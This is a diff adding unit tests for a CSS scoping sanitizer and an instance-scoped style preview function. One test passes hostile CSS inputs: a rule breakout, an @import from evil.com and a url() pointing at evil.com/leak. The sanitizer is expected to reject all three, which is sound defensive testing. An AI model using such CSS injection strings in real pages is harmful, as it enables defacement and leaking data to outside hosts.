@@ -28,6 +28,12 @@ describe('scopedCss', () => {
     expect(scopedCss('', 'color: red')).toBe('');
     expect(scopedCss('C8563719', 'color: red')).toBe('');
   });
+
+  it('rejects CSS declarations that try to break out of the rule or use url/at-rules', () => {
+    expect(scopedCss('c8563719', 'color: red; } body { display: none;')).toBe('');
+    expect(scopedCss('c8563719', '@import "https://evil.com/x.css"; color: red')).toBe('');
+    expect(scopedCss('c8563719', 'background: url(https://evil.com/leak)')).toBe('');
+  });
 });
 
 describe('applyPreview', () => {
@@ -46,6 +52,30 @@ describe('applyPreview', () => {
     expect(document.head.querySelectorAll('style').length).toBe(1);
     expect(document.head.querySelector('style')?.textContent).toContain('blue');
     undo();
+  });
+
+  it('scopes preview to a single instance when instanceScoped and instanceKey are provided', () => {
+    document.head.innerHTML = '';
+    document.body.innerHTML = `
+      <div>
+        <button data-frex-id="0000a1ff">First</button>
+        <button data-frex-id="0000a1ff">Second</button>
+      </div>
+    `;
+    const buttons = document.querySelectorAll('button');
+    const undo = applyPreview('0000a1ff', 'background-color: red', {
+      instanceScoped: true,
+      instanceKey: 'body > div:nth-of-type(1) > button:nth-of-type(2)',
+    });
+
+    expect(buttons[0]!.getAttribute('data-frex-preview-target')).toBeNull();
+    expect(buttons[1]!.getAttribute('data-frex-preview-target')).toBe('0000a1ff');
+    expect(document.head.querySelector('style')?.textContent).toContain(
+      '[data-frex-preview-target="0000a1ff"]',
+    );
+
+    undo();
+    expect(buttons[1]!.getAttribute('data-frex-preview-target')).toBeNull();
   });
 });
 
